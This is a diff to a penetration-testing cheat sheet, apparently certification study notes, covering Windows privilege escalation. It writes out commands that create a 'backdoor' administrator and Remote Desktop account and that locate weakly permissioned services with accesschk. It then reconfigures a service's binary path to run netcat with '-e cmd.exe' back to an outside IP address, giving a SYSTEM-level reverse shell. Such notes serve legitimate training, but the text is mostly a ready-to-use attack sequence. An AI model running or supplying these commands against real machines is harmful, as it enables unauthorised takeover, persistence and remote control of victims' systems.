@@ -341,17 +341,36 @@ Process
 For Vista and above    
 `icacls "C:\folder\file.exe"`    
 
-
+Process    
+`for /f "tokens=2 delims='='" %a in ('wmic service list full^|find /i "pathname"^|find /i /v "system32"') do @echo %a >> c:\windows\temp\permissions.txt`    
+`for /f eol^=^"^ delims^=^" %a in (c:\windows\temp\permissions.txt) do cmd.exe /c icacls "%a"`    
 
 **Adding user and adding user to administrator and remore desktop group in file**    
 `echo net user backdoor backdoor /add >> test.cmd`    
 `echo net localgroup administrators backdoor /add >> test.cmd`    
 `echo net localgroup "Remote Desktop users" backdoor /add >> test.cmd`    
 
+**RDP with shared folder from your kali**    
+`rdesktop 10.2.2.86 -u test -p test123 -r disk:tmp=/root/Desktop/OSCP`    
 
-Process    
-`for /f "tokens=2 delims='='" %a in ('wmic service list full^|find /i "pathname"^|find /i /v "system32"') do @echo %a >> c:\windows\temp\permissions.txt`    
-`for /f eol^=^"^ delims^=^" %a in (c:\windows\temp\permissions.txt) do cmd.exe /c icacls "%a"`    
+**Files that we can change bin path**    
+accesschk.exe /accepteula -uwcqv username * > report.txt    
+more report.txt
+
+**Check Permission for one of the services**    
+`accesschk-xp.exe /accepteula -ucqv <service_name>`
+
+**Check service configuration**    
+`sc qc <service_name>`    
+
+**Change the configuration for this service**    
+`sc config <service_name> binpath= "c:\inetpub\nc.exe -nv 10.11.0.105 5555 -e cmd.exe"`    
+`sc config <service_name> obj= ".\LocalSystem" password= "" sc config <service_name> start= "demand"`    
+
+**Stop and Start Service**    
+`sc stop <service_name>`    
+`sc start <service_name>`     
+
 
 ##### In Linux Environment    
 
